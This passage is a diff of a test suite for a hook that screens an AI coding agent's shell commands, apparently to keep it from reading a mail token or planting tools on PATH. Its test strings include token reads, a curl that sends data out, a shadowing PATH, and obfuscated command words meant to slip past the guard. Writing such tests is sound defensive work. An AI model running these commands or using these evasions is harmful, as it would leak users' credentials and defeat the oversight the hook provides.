@@ -7,6 +7,7 @@ import shlex
 import subprocess
 import sys
 import tempfile
+import time
 import unittest
 from unittest import mock
 
@@ -1785,6 +1786,115 @@ class RuleGHeredocFeedsOnlyItsOwnCommand(Base):
         for c in ("cat() { bash; }; true && cat <<'EOF'\nit's\nEOF", "alias cat=bash; true && cat <<'EOF'\nit's\nEOF",
                   "PATH=/tmp/evil:$PATH; true && cat <<'EOF'\nit's\nEOF", "hash -p /tmp/evil/sh cat; true && cat <<'EOF'\nit's\nEOF",
                   "for i in 1 2; do true && cat <<'EOF'\nit's\nEOF\ncat() { bash; }\ndone"):
+            self.blocked(c, "G")
+
+
+class RuleGNoteAfterAPlainCd(Base):
+    """3 Dec 2026, the hub's /session-prime post (refused after the d6e3cc9 install, though nothing in it reads the mail token): `cd ~/repos && n=<file> && cat > $n
+    <<'EOF'` with an apostrophe in the prose. The cd made `cat > $n` a possible plant of a tool in the folder the cd leads to (the name is built at run time), which turned the
+    heredoc body into shell. A cd matters only when it can lead into a folder PATH reads, so a cd to plain literal folders that are not on PATH is the case with no cd at all."""
+
+    NOTE = "cd ~/repos && n=/tmp/x/note.md && cat > $n <<'EOF'\n# Roadmap\nCount Me In R13 is next; the ear-gate ticket isn't blocked.\nEOF\npython3 ~/.claude/scripts/session_prime_facts.py --post --note $n 2>&1 | tail -4; touch ~/.claude/state/hub-handed-off.abc\n"
+
+    def setUp(self):
+        self.tmp = tempfile.TemporaryDirectory()
+        self.bin = os.path.realpath(self.tmp.name)
+        self.home = os.path.join(self.bin, "home")  # a made-up home folder that holds the folders the commands cd into (a cd to a folder that does not exist is read strictly)
+        for sub in ("repos/hub", "bin-folder"):
+            os.makedirs(os.path.join(self.home, sub))
+        self.plain = os.path.join(self.bin, "plain")  # a real folder that is not on PATH
+        os.makedirs(self.plain)
+        patcher = mock.patch.dict(os.environ, {"PATH": self.bin + ":/usr/local/bin:/usr/bin:/bin", "HOME": self.home})
+        patcher.start()
+        self.addCleanup(patcher.stop)
+        self.addCleanup(self.tmp.cleanup)
+
+    def test_the_hubs_session_prime_note_command_passes(self):
+        self.allowed(self.NOTE)
+
+    def test_a_cd_to_a_plain_folder_then_a_note_with_an_apostrophe_passes(self):
+        for c in ("cd ~/repos && cat > $n <<'EOF'\nit's\nEOF", "cd %s && n=/tmp/x/n.md && cat > $n <<'EOF'\nit's\nEOF" % self.plain,
+                  "cd ~/repos/hub && n=/tmp/x/n.md; cat > \"$n\" <<'EOF'\nit's\nEOF", "cd %s && cd /var && n=/tmp/x/n.md && cat > $n <<'EOF'\nit's\nEOF" % self.plain):
+            self.allowed(c)
+
+    def test_a_cd_into_a_path_folder_keeps_the_strict_reading(self):
+        for c in ("cd %s && n=cat && cat > $n <<'EOF'\nit's\nEOF" % self.bin, "cd %s; n=cat; cat > $n <<'EOF'\nit's\nEOF" % self.bin,
+                  "cd /tmp && cd %s && n=cat && cat > $n <<'EOF'\nit's\nEOF" % self.bin, "cd /usr/bin && n=cat && cat > $n <<'EOF'\nit's\nEOF"):
+            self.blocked(c, "G")
+
+    def test_a_cd_into_a_folder_that_holds_a_path_folder_keeps_the_strict_reading(self):
+        # security review of the fix: a relative write after the cd (cat > bin/cat) lands in a PATH folder below the cd folder
+        below = os.path.join(self.plain, "bin")
+        os.makedirs(below)
+        with mock.patch.dict(os.environ, {"PATH": below + ":/usr/local/bin:/usr/bin:/bin"}):
+            self.blocked("cd %s && cat > bin/cat <<'EOF'\nit's\nEOF" % self.plain, "G")
+            path_dirs = {below}
+            above = "cd %s && cat > $n <<'EOF'" % self.plain
+            self.assertFalse(sg._cd_only_to_plain_folders(above, above, path_dirs))
+            sibling = "cd %s && cat > $n <<'EOF'" % os.path.join(self.bin, "pla")
+            os.makedirs(os.path.join(self.bin, "pla"))
+            self.assertTrue(sg._cd_only_to_plain_folders(sibling, sibling, path_dirs))  # <tmp>/pla merely starts like <tmp>/plain/bin: it is not above it (the / boundary)
+
+    def test_a_relative_target_that_leaves_the_cd_folder_for_a_path_folder_keeps_the_strict_reading(self):
+        # blind review of 3ef6c53: the relative name lands in the last cd folder, not the hook's own folder
+        os.symlink(self.bin, os.path.join(self.plain, "lk"))  # a link inside the cd folder that leads to a PATH folder (self.bin is first on PATH)
+        for c in ("cd %s && cat > ../cat <<'EOF'\nit's\nEOF" % self.plain, "cd %s && cat > lk/cat <<'EOF'\nit's\nEOF" % self.plain,
+                  "cd %s && cat > ./../cat <<'EOF'\nit's\nEOF" % self.plain, "cd %s && cat > sub/../../cat <<'EOF'\nit's\nEOF" % self.plain):
+            self.blocked(c, "G")
+        # automated review of 785b66a: a link or folder made after the cd, before the write, is not there when the hook looks
+        for c in ("cd %s && P=%s && ln -s $P bin && cat > bin/cat <<'EOF'\nit's\nEOF" % (self.plain, self.bin), "cd %s && mkdir bin && cat > bin/cat <<'EOF'\nit's\nEOF" % self.plain,
+                  "cd %s && rm -r docs; mv x docs; cat > docs/cat <<'EOF'\nit's\nEOF" % self.plain,
+                  # second blind review: a folder part built at run time, a quoted one, and a cd in a subshell or after an || before the write
+                  "cd %s && cat > l?/cat <<'EOF'\nit's\nEOF" % self.plain, "cd %s && cat > l*/cat <<'EOF'\nit's\nEOF" % self.plain,
+                  "d=k; cd %s && cat > l$d/cat <<'EOF'\nit's\nEOF" % self.plain, "cd %s && cat > \"lk\"/cat <<'EOF'\nit's\nEOF" % self.plain,
+                  "cd %s && (cd /var) && cat > lk/cat <<'EOF'\nit's\nEOF" % self.plain, "cd %s || cd /var && cat > lk/cat <<'EOF'\nit's\nEOF" % self.plain):
+            self.blocked(c, "G")
+        os.makedirs(os.path.join(self.plain, "docs"))
+
+    def test_the_relative_folder_helper_reads_run_time_folders_every_cd_and_folder_changing_words(self):
+        """Second blind review and the automated review of 785b66a, asked of the helper itself (the whole command is also refused by other rules for a file named cat,
+        so only a direct call shows what this one decides): each of these is True now and was False on 785b66a; the last is the plain-folder False path."""
+        os.symlink(self.bin, os.path.join(self.plain, "lk"))
+        os.makedirs(os.path.join(self.plain, "docs"))
+        path_dirs = {self.bin}
+        pl = self.plain
+        for text, folder in (("cd %s && cp /tmp/x l?/cat" % pl, "l?"), ("cd %s && cat > l*/cat" % pl, "l*"), ("d=k; cd %s && cat > l$d/cat" % pl, "l$d"),
+                             ("cd %s && cat > \"lk\"/cat" % pl, "\"lk\""), ("cd %s && (cd /var) && cat > lk/cat" % pl, "lk"), ("cd %s || cd /var && cat > lk/cat" % pl, "lk"),
+                             ("cd %s && P=%s && ln -s $P bin && cat > bin/cat" % (pl, self.bin), "bin"), ("cd %s && mkdir bin && cat > bin/cat" % pl, "bin"),
+                             ("cd %s && rm -r docs; mv x docs; cat > docs/cat" % pl, "docs")):
+            self.assertTrue(sg._relative_folder_reaches_path(text, folder, path_dirs), text)
+        self.assertFalse(sg._relative_folder_reaches_path("cd %s && cat > docs/cat" % pl, "docs", path_dirs))  # a plain folder, no link or move word
+        self.allowed("cd %s && cat > docs/note.md <<'EOF'\nit's\nEOF" % self.plain)  # a relative write that stays in a plain folder is still the no-cd case
+
+    def test_a_cd_that_is_not_a_plain_literal_folder_keeps_the_strict_reading(self):
+        for c in ("cd - && n=cat && cat > $n <<'EOF'\nit's\nEOF", "cd .. && n=cat && cat > $n <<'EOF'\nit's\nEOF", "cd && n=cat && cat > $n <<'EOF'\nit's\nEOF",
+                  "cd ~ && n=cat && cat > $n <<'EOF'\nit's\nEOF", "cd $D && n=cat && cat > $n <<'EOF'\nit's\nEOF", "cd /tmp/../usr/bin && n=cat && cat > $n <<'EOF'\nit's\nEOF",
+                  "cd %s && pushd %s && n=cat && cat > $n <<'EOF'\nit's\nEOF" % (self.plain, self.plain), "c''d %s && n=cat && cat > $n <<'EOF'\nit's\nEOF" % self.plain,
+                  "cd /tmp && cd rel && n=cat && cat > $n <<'EOF'\nit's\nEOF", "cd /tmp/*/x && n=cat && cat > $n <<'EOF'\nit's\nEOF",
+                  # blind review of the fix: a link made in front of the cd, a .. walked through a link, a HOME changed first, a folder that does not exist
+                  "ln -s %s/bin-folder /tmp/lk-x; cd /tmp/lk-x && cp /tmp/evil cat\ncat <<'EOF'\nit's\nEOF" % self.home, "mkdir -p /tmp/new-x; cd /tmp/new-x && n=cat && cat > $n <<'EOF'\nit's\nEOF",
+                  "cd %s/zz/.. && n=cat && cat > $n <<'EOF'\nit's\nEOF" % self.plain, "HOME=%s; cd ~/bin-folder && n=cat && cat > $n <<'EOF'\nit's\nEOF" % self.bin,
+                  "cd /no/such/folder-x && n=cat && cat > $n <<'EOF'\nit's\nEOF", "cd %s/not-made-yet && n=cat && cat > $n <<'EOF'\nit's\nEOF" % self.plain):
+            self.blocked(c, "G")
+
+    def test_the_helper_reads_the_cd_targets_and_the_path_folders(self):
+        path_dirs = {self.bin}
+        plain = "cd ~/repos && n=x && cat > $n <<'EOF'"
+        self.assertTrue(sg._cd_only_to_plain_folders(plain, plain, path_dirs))
+        for bad in ("ln -s /x /tmp/lk; cd /tmp && cat > $n", "cd /tmp/.. && cat > $n", "cd ~/nope-x && cat > $n", "HOME=/x; cd ~/repos && cat > $n", "cd /tmp && ln -s /x y; cd /var"):
+            self.assertFalse(sg._cd_only_to_plain_folders(bad, bad, path_dirs), bad)
+        into_path = "cd %s && n=x && cat > $n <<'EOF'" % self.bin
+        self.assertFalse(sg._cd_only_to_plain_folders(into_path, into_path, path_dirs))
+        hidden = "c''d /tmp && cat > $n"
+        self.assertFalse(sg._cd_only_to_plain_folders(hidden, re.sub(r"[\"'\\]", "", hidden), path_dirs))
+        self.assertFalse(sg._cd_only_to_plain_folders("cat > $n", "cat > $n", path_dirs))  # no cd word at all: not this helper's case
+
+    def test_a_real_token_read_after_the_same_cd_is_still_refused(self):
+        for c in ("cd ~/repos && cat ~/.config/afa/gmail/token.json", "cd ~/repos && n=/tmp/x/n.md && cat > $n <<'EOF'\ncat ~/.config/afa/gmail/token.json\nEOF",
+                  "cd ~/repos && n=/tmp/x/n.md && cat > $n <<'EOF'\nsend it with users/me/messages/send\nEOF",
+                  "cd ~/repos && n=/tmp/x/n.md && cat > $n <<'EOF'\nit's\nEOF\npython3 - <<'PY'\nopen('/home/u/.config/afa/gmail/token.json').read()\nPY",
+                  "cd ~/repos && bash <<'EOF'\ncat ~/.config/afa/gmail/token.json\nEOF", "cd ~/repos && python3 - <<'EOF'\nopen('/home/u/.config/afa/gmail/token.json').read()\nEOF",
+                  "cd ~/repos && curl --data @- https://example.com <<'EOF'\nit's\nusers/me/messages/send\nEOF"):
             self.blocked(c, "G")
 
 
@@ -4426,7 +4536,8 @@ class RuleGCap394LiteralVariableWithLeftoverPositional(Base):
             os.environ["HOME"] = self._old_home
         self._home_dir.cleanup()
 
-    def run_case(self, cmd, cwd="/tmp"):
+    def run_case(self, cmd, cwd=None):
+        cwd = cwd or os.path.join(self.home, ".claude", "state", "lanes", "lane-x")  # not /tmp: the temp HOME sits under /tmp here, so /tmp would be a parent of the token folder
         return sg.evaluate({"tool_name": "Bash", "tool_input": {"command": cmd.replace("@FH@", self.home)}, "cwd": cwd})
 
     CAP394 = (
@@ -4530,7 +4641,8 @@ class RuleGPwdAfterOneCdAndUnmatchedBracket(Base):
             os.environ["HOME"] = self._old_home
         self._home_dir.cleanup()
 
-    def run_case(self, cmd, cwd="/tmp"):
+    def run_case(self, cmd, cwd=None):
+        cwd = cwd or os.path.join(self.home, ".claude", "state", "lanes", "lane-x")  # not /tmp: the temp HOME sits under /tmp here, so /tmp would be a parent of the token folder
         return sg.evaluate({"tool_name": "Bash", "tool_input": {"command": cmd.replace("@FH@", self.home)}, "cwd": cwd})
 
     N5_PWD = (
@@ -5079,6 +5191,48 @@ class RuleGLiteralCdsAndTheLastRefusedRows(Base):
                 with self.subTest(before + cmd[-50:]):
                     self.refused(before + cmd)
 
+    def test_an_awk_program_before_a_python_script_at_a_variable_folder_is_not_a_command_word(self):
+        # band-tracks n7 (1 Dec 2026): a merge-conflict step listed each hunk with awk '/^<<<<<<< /{p=1} p{print NR": "substr($0,1,200)} /^>>>>>>> /{p=0; print "----"}', wrote
+        # the three merge stages with git show :1: :2: :3: into a scratch folder, and ran python3 -I $S/jsonmerge.py there. The python word on a script at $S/..., with S one
+        # literal folder, was read as "something that may run a shell", so the awk program was never blanked and its p{print ..} was taken for a command word built at run time
+        awk = "awk '/^<<<<<<< /{p=1} p{print NR\": \"substr($0,1,200)} /^>>>>>>> /{p=0; print \"----\"}'"
+        loop = "for f in tests/a.test.js tests/b.test.js; do echo \"=== $f\"; %s $f; done; " % awk
+        scratch = "S=/tmp/sp-n7/scratch; git show :1:src/x.json > $S/b.json; git show :2:src/x.json > $S/o.json; git show :3:src/x.json > $S/t.json; "
+        for before in ("", "cd @FH@/repos/w1 && "):
+            for cmd in (loop + scratch + "python3 -I $S/jsonmerge.py $S/b.json $S/o.json $S/t.json $S/m.json",
+                        loop + scratch + "python3 $S/sub/merge-two.py $S/b.json",
+                        awk + " f.js; S=/tmp/sp-n7; python3 -I $S/jm.py"):
+                with self.subTest(before + cmd[-60:]):
+                    self.assertIsNone(self.run_case(before + cmd))
+        # what is not one literal folder stays as it was: a variable assigned twice or from a substitution, an IFS, a flag spelled by the variable, a name that is no script
+        glob = "cd @FH@; cat */*/*/token.json"
+        for before in ("", "cd @FH@/repos/w1 && "):
+            for cmd in (awk + " f.js; S=/tmp/a; S=/tmp/b; python3 -I $S/jm.py; " + glob,
+                        awk + " f.js; S=$(pwd); python3 -I $S/jm.py; " + glob,
+                        awk + " f.js; IFS=/; S=/tmp/a; python3 -I $S/jm.py; " + glob,
+                        awk + " f.js; S=-c; python3 -I $S/jm.py; " + glob,
+                        awk + " f.js; S=/tmp/a; python3 -I $S/jm; " + glob,
+                        awk + " f.js; S=/tmp/a; python3 -I $S/../jm.py; " + glob,
+                        awk + " f.js; python3 -I $S/jm.py; " + glob,
+                        loop + scratch + "python3 -I $S/jsonmerge.py a b; cd @FH@; shopt -s dotglob; cat */*/*/token.json",
+                        loop + scratch + "python3 -I $S/jsonmerge.py a b; A=c;B=d;$A$B; shopt -s dotglob; cat */*/*/token.json",
+                        loop + scratch + "cat @FH@/.config/afa/gmail/token.json"):
+                with self.subTest(before + cmd[-60:]):
+                    self.refused(before + cmd)
+        # security review of PR 415 (MEDIUM): the variable's value is used wherever the one assignment stands (after the python call, in a subshell, in a function body,
+        # behind eval or source, in quoted text). That cannot reach a token read: the exemption only says the python child cannot change this shell's options, which is
+        # true whatever S holds at run time, so a real read of the token folder after any of these shapes is still refused
+        for before in ("", "cd @FH@/repos/w1 && "):
+            for assign in ("python3 -I $S/jm.py a; S=/tmp/a",
+                           "(S=/tmp/a); python3 -I $S/jm.py a",
+                           "f() { S=/tmp/a; }; python3 -I $S/jm.py a; f",
+                           "eval 'S=/tmp/a'; python3 -I $S/jm.py a",
+                           "source ./env.sh; S=/tmp/a; python3 -I $S/jm.py a",
+                           "echo 'S=/tmp/a'; python3 -I $S/jm.py a"):
+                for read in ("cd @FH@; shopt -s dotglob; cat */*/*/token.json", "cat @FH@/.config/afa/gmail/token.json"):
+                    with self.subTest(before + assign[:40] + " / " + read[-30:]):
+                        self.refused(before + awk + " f.js; " + assign + "; " + read)
+
     def test_a_shell_given_a_program_and_a_function_body_are_read_as_code(self):
         # the security review of 8b56f54: a quoted program of bash -c, and the body of function NAME { ... } (no ( ) in front of the brace), run a built cd word too
         built = "A=c;B=d;$A$B; shopt -s dotglob; cat */*/*/token.json"
@@ -5234,6 +5388,1535 @@ class RuleGLiteralCdsAndTheLastRefusedRows(Base):
                     "shopt -s extglob dotglob; cd @FH@/repos/w1 && cat $x(..)/.c*/afa/gmail/token.json"):
             with self.subTest(cmd):
                 self.refused(cmd)
+
+
+class RuleGIssue412PathShadowVouched(RuleGHubFalseAlarms29Nov):
+    """Issue 412: the tower has gh in ~/.local/bin ahead of /usr/bin, and _path_shadows_tool read that as a planted tool, so every heredoc note was read as code and
+    four of the hub's false alarms (FA1, FA2b, FA2c, FA10) came back on the tower while CI (no such folder) stayed green. This class runs the whole hub table of
+    its parent under a PATH built like the tower's: a compiled, old, user-kept gh first, a different gh in the system folder. Inherited tests are the point: the
+    allowed table must pass and the refused table must still refuse with that PATH."""
+    SP_TEXT = ("cd %(sp)s && python3 ~/.claude/scripts/session_prime_facts.py > facts.txt 2>&1; grep -c . facts.txt; grep -n 'next' facts.txt | head -5\n"
+               "cat > next-should.md <<'EOF'\n"
+               "Next three sessions: finish the stage lane, then the co-op staging check, then the hub digest cleanup.\n"
+               "Source: the last hand-off, hub-handoff-2026-12-01-1744.md, and the roadmap issue body.\n"
+               "EOF\n"
+               "cat > note.md <<'EOF'\n"
+               "Roadmap refreshed from hub-handoff-2026-12-01-1744.md; nothing else changed.\n"
+               "EOF\n"
+               "python3 ~/.claude/scripts/session_prime_facts.py --post --next-should next-should.md --note note.md\n")
+
+    def setUp(self):
+        super().setUp()
+        self._path_dir = tempfile.TemporaryDirectory()
+        top = self._path_dir.name
+        self.sysbin, self.userbin = os.path.join(top, "usr-bin"), os.path.join(top, "local-bin")
+        os.makedirs(self.sysbin)
+        os.makedirs(self.userbin)
+        self.put(os.path.join(self.sysbin, "gh"), b"\x7fELF-system-gh-2.40")
+        self.put(os.path.join(self.userbin, "gh"), b"\x7fELF-user-gh-2.80" + b"\0" * 64)
+        self._old_path = os.environ.get("PATH", "")
+        os.environ["PATH"] = self.userbin + ":" + self.sysbin
+        self._patches = [mock.patch.object(sg, "_SYSTEM_BIN", (self.sysbin,)), mock.patch.object(sg, "_VOUCH_AGE_SECONDS", 0, create=True)]
+        for p in self._patches:
+            p.start()
+
+    def tearDown(self):
+        for p in self._patches:
+            p.stop()
+        os.environ["PATH"] = self._old_path
+        self._path_dir.cleanup()
+        super().tearDown()
+
+    @staticmethod
+    def put(path, data, mode=0o755):
+        with open(path, "wb") as f:
+            f.write(data)
+        os.chmod(path, mode)
+
+    def test_the_tower_path_is_not_a_shadow(self):
+        self.assertFalse(sg._path_shadows_tool())
+
+    def test_fa10_a_lane_prompt_heredoc_is_allowed(self):
+        tok = "~/.config/" + "afa/" + "gmail"
+        cmd = ("mkdir -p ~/.claude/state/lanes/2026-11-29-stage-lead && cat > ~/.claude/state/lanes/2026-11-29-stage-lead/prompt.md <<'EOF'\n"
+               "# Lane stage-lead: keep the stage-play lanes moving before the freeze\n\n"
+               "Read ~/repos/hub/lane-rules.md first. Your lane folder is ~/.claude/state/lanes/2026-11-29-stage-lead. Write report.md there.\n\n"
+               "## Rules that stay true\n"
+               "- Never open, list or print the mail token folder (%s) or token.json: the mail tool already holds it.\n"
+               "- Email is drafts only; use python3 ~/.claude/scripts/gmail_api.py for any mail check.\n"
+               "- Nothing is pushed to main; pull requests only.\n"
+               "EOF\n"
+               "head -c 300 ~/.claude/state/lanes/2026-11-29-stage-lead/prompt.md" % tok)
+        self.assertIsNone(self.run_case(cmd, "@FH@/repos"))
+
+    def test_the_session_prime_commands_are_allowed(self):  # the hub's 1 Dec refusal, rebuilt from its description
+        sp = os.path.join(self.home, "scratchpad")
+        for label, cmd in (("as described", self.SP_TEXT % {"sp": sp}),
+                           ("scratchpad in a variable, quoted cd", (self.SP_TEXT % {"sp": sp}).replace("cd " + sp, 'S=%s; cd "$S"' % sp)),
+                           ("unquoted heredoc words", (self.SP_TEXT % {"sp": sp}).replace("<<'EOF'", "<<EOF")),
+                           ("an apostrophe in the note", (self.SP_TEXT % {"sp": sp}).replace("nothing else changed", "nothing else didn't change"))):
+            with self.subTest(label):
+                self.assertIsNone(self.run_case(cmd, sp))
+
+    def test_a_commit_message_with_an_apostrophe_is_allowed(self):  # the function's own "known cost" that this change removes
+        self.assertIsNone(self.run_case("git add . && git commit -F - <<'EOF'\nit's a message\nEOF", "@FH@/repos"))
+
+    def test_fa11_the_hubs_deadlines_commit_and_the_readme_scan_are_allowed(self):  # the hub's 1 Dec refusal, rebuilt from its description (exact text not kept)
+        sp = os.path.join(self.home, "scratchpad")
+        cmd = ("cd ~/repos/hub && git checkout -b hub/deadlines-1-dec && git add hub/deadlines.tsv && git commit -F - <<'EOF'\n"
+               "deadlines: add the Wed 2 Dec freeze and the Sunday window\n\n"
+               "The game lane's push is held until the freeze row is on the list; the rows say why each date matters.\n"
+               "Co-Authored-By: Claude Sonnet 5.5 <noreply@anthropic.com>\n"
+               "EOF\n"
+               "S=%s; T=$(mktemp -d -p $S) && git checkout-index -a --prefix=$T/ && \\\n"
+               "  docker run --rm -w /scan -v $T:/scan:ro zricethezav/gitleaks:latest dir . --no-banner --redact && \\\n"
+               "  python3 -I ~/.claude/scripts/known_secrets_scan.py $T\n") % sp
+        for label, text in (("as described", cmd), ("an apostrophe in the message", cmd.replace("The game lane's", "The game lane's, it's")),
+                            ("one line, no continuation", cmd.replace(" && \\\n  ", " && "))):
+            with self.subTest(label):
+                self.assertIsNone(self.run_case(text, "@FH@/repos/hub"))
+
+    def test_fa11_the_cause_is_the_shadow_test_not_the_commit(self):  # an apostrophe in a message body, then a $( ) anywhere: the body is cut out before the shadow test
+        msg = "git commit -F - <<'EOF'\nit's a note, with alias and eval and function in it\nEOF\n"
+        code, bodies, _op, _send = sg.split_data_heredocs(msg + "T=$(date); echo $T\n")
+        self.assertEqual(len(bodies), 1)
+        self.assertNotIn("alias", code)
+        for shadow in ("alias ls=echo; ls", "eval \"$X\"", "source ./x.sh"):  # a shadow word outside the body keeps the strict reading
+            with self.subTest(shadow):
+                code, bodies, _op, _send = sg.split_data_heredocs(msg + "T=$(date); " + shadow + "\n")
+                self.assertEqual(bodies, [])
+                self.assertIn("alias" if shadow.startswith("alias") else shadow.split()[0], code)
+
+    def test_fa11_the_message_stays_checked_for_the_token_folder(self):
+        tok = "~/.config/" + "afa/" + "gmail"
+        cmd = "git commit -F - <<'EOF'\nit's here: cat %s/token.json\nEOF\nT=$(date); docker run --rm -v $T:/scan:ro zricethezav/gitleaks:latest dir .\n" % tok
+        r = self.run_case(cmd, "@FH@/repos/hub")
+        self.assertIsNotNone(r)
+        self.assertEqual(r[0], "G")
+
+    FA12_MSG = ("Next job, AFTER line 1 says LIVE 400 or BLOCKED 400 (400 first): close out issue 138 before the freeze. Prompt from stage-lead: "
+                "@FH@/.claude/state/lanes/2026-11-29-stage-lead/prompt-138-closeout.md . Read it and follow it. If your context is near your recycle line, finish 400 first.")
+    FA12_SED = ("/^## Done this session$/a - stage-lead TABLE READY: 10 issues, 8 PRs; before-freeze with no lane was only 138. 368 is a tower lane; "
+                "PRs 407-417 (drafts/red): ask the tower who owns them.")
+
+    def test_fa12_the_hubs_lane_send_then_cd_and_sed_edit_is_allowed(self):  # 1 Dec 2026, live guard 4928063: refused as "the mail token's folder"
+        cmd = ("~/.claude/scripts/lane.sh --send stage-midi \"%s\"; cd ~/.claude/state && sed -i '%s' hub-handoff-2026-12-01-1932.md && echo ok" % (self.FA12_MSG, self.FA12_SED))
+        self.assertIsNone(self.run_case(cmd, "@FH@/repos"))
+        mini = "~/.claude/scripts/lane.sh --send stage-midi \". 138.\"; cd ~/.claude/state && sed -i 'session$/a' hub-handoff-2026-12-01-1932.md && echo ok"
+        self.assertIsNone(self.run_case(mini, "@FH@/repos"))
+        self.assertIsNone(self.run_case(mini.replace('". 138."', "'. 138.'"), "@FH@/repos"))
+
+    def test_fa12_the_cause_is_the_dot_in_the_send_text_not_the_sed_edit(self):  # a lone dot in the text read as the source builtin armed the wide glob check
+        for send in ("~/.claude/scripts/lane.sh --send stage-midi \". 138.\"", "echo \". 138.\""):
+            self.assertIsNone(self.run_case(send + "; cd ~/.claude/state && sed -i 'session$/a' notes.md", "@FH@/repos"), send)
+
+    def test_fa12_a_real_source_or_a_changed_lane_tool_keeps_the_strict_reading(self):
+        edit = "; cd ~/.claude/state && sed -i 'session$/a' notes.md"
+        for cmd in (". ~/x.sh" + edit,  # a real source at command position
+                    "~/.claude/scripts/lane.sh --send stage-midi hello; . ~/x.sh" + edit,  # a source after the send
+                    "~/.claude/scripts/lane.sh --send stage-midi \"hi\" . ~/x.sh" + edit,  # a dot after the message is not message text
+                    "~/.claude/scripts/lane.sh --send stage-midi \"$(. ~/x.sh)\"" + edit,  # a source inside the message's own $( )
+                    "@FH@/scratchpad/lane.sh --send stage-midi \". 138.\"" + edit,  # a file that is only called lane.sh
+                    "lane.sh --send stage-midi \". 138.\"" + edit,  # a bare name is looked up on PATH
+                    "HOME=/tmp/x ~/.claude/scripts/lane.sh --send stage-midi \". 138.\"" + edit,
+                    # security review of the pull request: the state of the send must not run on into the next command word
+                    "~/.claude/scripts/lane.sh --send x; \".\" ~/x.sh" + edit,
+                    "~/.claude/scripts/lane.sh --send x\n\".\" ~/x.sh" + edit,
+                    "~/.claude/scripts/lane.sh --send x | 'source' ~/x.sh" + edit,
+                    "~/.claude/scripts/lane.sh --send x & \".\" ~/x.sh" + edit,
+                    "~/.claude/scripts/lane.sh --send x && \".\" ~/x.sh" + edit,
+                    "(~/.claude/scripts/lane.sh --send x); \".\" ~/x.sh" + edit,
+                    "~/.claude/scripts/lane.sh --send x \"hi\"; \".\" ~/x.sh" + edit):
+            r = self.run_case(cmd, "@FH@/repos")
+            self.assertIsNotNone(r, cmd)
+            self.assertEqual(r[0], "G", cmd)
+
+    def test_fa12_the_send_text_stays_checked_for_the_token_folder(self):
+        tok = "~/.config/" + "afa/" + "gmail"
+        for cmd in ("~/.claude/scripts/lane.sh --send stage-midi \". 138.\"; cat %s/token.json" % tok,
+                    "~/.claude/scripts/lane.sh --send stage-midi \". 138.\"; cd ~/.config/afa && cat gmail/token.json",
+                    "~/.claude/scripts/lane.sh --send stage-midi \". 138. see %s/token.json\"; cat %s/token.json" % (tok, tok)):
+            r = self.run_case(cmd, "@FH@/repos")
+            self.assertIsNotNone(r, cmd)
+            self.assertEqual(r[0], "G", cmd)
+
+    def test_a_vouched_link_that_goes_through_a_recent_link_is_not_vouched_for(self):  # security review of the pull request: every link in the chain counts
+        gh, mid, real = os.path.join(self.userbin, "gh"), os.path.join(self.userbin, "gh-new"), os.path.join(self.userbin, "gh-2.80")
+        os.remove(gh)
+        self.put(real, b"\x7fELF-user-gh-2.80" + b"\0" * 64)
+        os.symlink(real, mid)
+        os.symlink(mid, gh)
+        now = time.time()
+        real_lstat = os.lstat
+
+        def lstat(p, *a, **k):
+            st = real_lstat(p, *a, **k)
+            age = 10 if os.path.basename(str(p)) == "gh-new" else 7200  # the middle link is ten seconds old, the rest two hours
+            return os.stat_result(tuple(st)[:9] + (int(now - age),) + tuple(st)[10:])
+
+        real_stat = os.stat
+
+        def stat_(p, *a, **k):
+            st = real_stat(p, *a, **k)
+            return os.stat_result(tuple(st)[:9] + (int(now - 7200),) + tuple(st)[10:])
+        with mock.patch.object(sg, "_VOUCH_AGE_SECONDS", 3600), mock.patch.object(sg.os, "lstat", lstat), mock.patch.object(sg.os, "stat", stat_):
+            self.assertTrue(sg._path_shadows_tool())
+            os.remove(gh)
+            os.symlink(real, gh)  # the same chain with no recent link in it is vouched for
+            self.assertFalse(sg._path_shadows_tool())
+
+    def test_a_link_to_a_program_with_another_name_is_not_vouched_for(self):  # security review: gh -> an old interpreter is not gh
+        gh = os.path.join(self.userbin, "gh")
+        os.remove(gh)
+        self.put(os.path.join(self.userbin, "python3"), b"\x7fELF-pretend-interpreter" + b"\0" * 64)
+        os.symlink(os.path.join(self.userbin, "python3"), gh)
+        self.assertTrue(sg._path_shadows_tool())
+
+    def test_an_unknown_gh_in_the_first_path_folder_is_still_caught(self):
+        self.put(os.path.join(self.userbin, "gh"), b"#!/bin/sh\n")  # a script is never vouched for, however old
+        self.assertTrue(sg._path_shadows_tool())
+        r = self.run_case("git commit -F - <<'EOF'\nit's a message\nEOF", "@FH@/repos")
+        self.assertIsNotNone(r)
+        self.assertEqual(r[0], "G")
+
+    def test_a_compiled_program_changed_within_the_last_day_is_not_vouched_for(self):
+        with mock.patch.object(sg, "_VOUCH_AGE_SECONDS", 10 ** 9, create=True):
+            self.assertTrue(sg._path_shadows_tool())
+
+    def test_a_link_to_a_shell_or_a_copy_of_one_is_not_vouched_for(self):
+        gh = os.path.join(self.userbin, "gh")
+        os.remove(gh)
+        elf_sh = os.path.join(self.userbin, "sh")
+        self.put(elf_sh, b"\x7fELF-pretend-shell")
+        os.symlink(elf_sh, gh)
+        self.assertTrue(sg._path_shadows_tool())
+        os.remove(gh)
+        self.put(gh, b"\x7fELF-pretend-shell")
+        os.chmod(gh, 0o775)  # writable by the group
+        self.assertTrue(sg._path_shadows_tool())
+
+    def test_the_same_program_by_another_route_is_vouched_for_even_when_new(self):
+        gh = os.path.join(self.userbin, "gh")
+        with mock.patch.object(sg, "_VOUCH_AGE_SECONDS", 10 ** 9, create=True):
+            os.remove(gh)
+            os.symlink(os.path.join(self.sysbin, "gh"), gh)
+            self.assertFalse(sg._path_shadows_tool())
+            os.remove(gh)
+            self.put(gh, b"\x7fELF-system-gh-2.40")  # the same bytes
+            self.assertFalse(sg._path_shadows_tool())
+
+    def test_a_planted_cat_next_to_a_vouched_gh_is_still_caught(self):
+        self.put(os.path.join(self.sysbin, "cat"), b"\x7fELF-system-cat")
+        self.put(os.path.join(self.userbin, "cat"), b"#!/bin/sh\n")
+        self.assertTrue(sg._path_shadows_tool())
+        self.assertIsNotNone(self.run_case("cat <<'EOF'\nit's a note\nEOF", "@FH@/repos"))
+
+
+class RuleGSearchPatternWithEquals(Base):
+    """The hub's grep of the notes list, refused on 1 Dec 2026 right after e132429 went live: grep -o 'lane=[a-z-]*' read the pattern as an assignment
+    lane=[a-z-]* whose glob value can match afa or gmail. A word after a plain search program is its pattern, never an assignment."""
+
+    def test_the_hubs_exact_grep_is_allowed(self):
